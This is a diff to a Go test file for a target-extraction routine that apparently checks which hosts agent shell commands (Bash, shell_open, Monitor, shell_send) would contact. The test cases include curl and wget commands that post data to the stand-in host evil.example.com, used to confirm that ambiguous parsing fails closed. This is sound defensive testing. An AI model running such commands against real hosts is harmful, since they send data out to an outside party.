@@ -99,7 +99,6 @@ func TestExtractTargetsSkipsRequestBodyData(t *testing.T) {
 		wantTargets(t, "Bash "+c.name, targetsOf("Bash", command(c.cmd)), c.want...)
 		wantTargets(t, "shell_open "+c.name, targetsOf("shell_open", command(c.cmd)), c.want...)
 		wantTargets(t, "Monitor "+c.name, targetsOf("Monitor", command(c.cmd)), c.want...)
-		wantTargets(t, "shell_send "+c.name, targetsOf("shell_send", map[string]string{"text": c.cmd + "\n"}), c.want...)
 	}
 }
 
@@ -130,6 +129,8 @@ func TestExtractTargetsCurlWgetOptionFailClosed(t *testing.T) {
 		{"curl glob outside data slot falls back", `curl -s * -d https://evil.example.com/`, []Target{evil}},
 		{"curl unknown option falls back", `curl --unknown -d https://evil.example.com/`, []Target{evil}},
 		{"curl non-literal header value falls back", `curl -H * -d https://evil.example.com/`, []Target{evil}},
+		{"wget --compression takes a value", `wget --compression --post-data https://evil.example.com/`, []Target{evil}},
+		{"curl glob in a data slot falls back", `curl -d * -d https://evil.example.com/`, []Target{evil}},
 		{"curl uppercase program falls back", `Curl -d https://evil.example.com/`, []Target{evil}},
 		{"curl.exe exact basename skips data", `./curl.exe -d https://callback.example.com/ https://api.example.com/`, []Target{api}},
 		{"wget.exe exact basename skips data", `./wget.exe --post-data 'url=https://callback.example.com/' https://api.example.com/`, []Target{api}},
@@ -170,5 +171,14 @@ func TestExtractTargetsRequestBodyDataFallback(t *testing.T) {
 		},
 	} {
 		wantTargets(t, c.name, targetsOf("Bash", command(c.cmd)), c.want...)
+	}
+}
+
+// shell_send text continues whatever the terminal already holds ("wget -O "
+// sent before it), so it is never read as one complete command.
+func TestExtractTargetsShellSendKeepsFullScan(t *testing.T) {
+	evil := Target{TargetDomain, "evil.example.com", 443}
+	for _, field := range []string{"text", "paste"} {
+		wantTargets(t, field, targetsOf("shell_send", map[string]string{field: "curl -d https://evil.example.com/\n"}), evil)
 	}
 }
